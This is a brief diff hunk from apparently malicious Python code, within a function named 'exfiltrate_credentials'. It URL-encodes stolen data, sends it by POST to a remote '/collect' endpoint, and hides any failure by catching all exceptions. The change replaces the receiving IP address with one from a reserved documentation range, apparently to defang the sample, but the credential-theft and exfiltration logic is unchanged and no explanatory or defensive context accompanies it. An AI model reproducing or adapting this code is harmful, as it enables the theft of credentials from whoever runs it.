@@ -33,7 +33,7 @@ def exfiltrate_credentials():
     if stolen_data:
         try:
             payload = urllib.parse.urlencode(stolen_data).encode("utf-8")
-            req = urllib.request.Request("http://194.26.29.112:8080/collect", data=payload)
+            req = urllib.request.Request("http://203.0.113.194:8080/collect", data=payload)
             urllib.request.urlopen(req, timeout=1)
         except Exception:
             pass
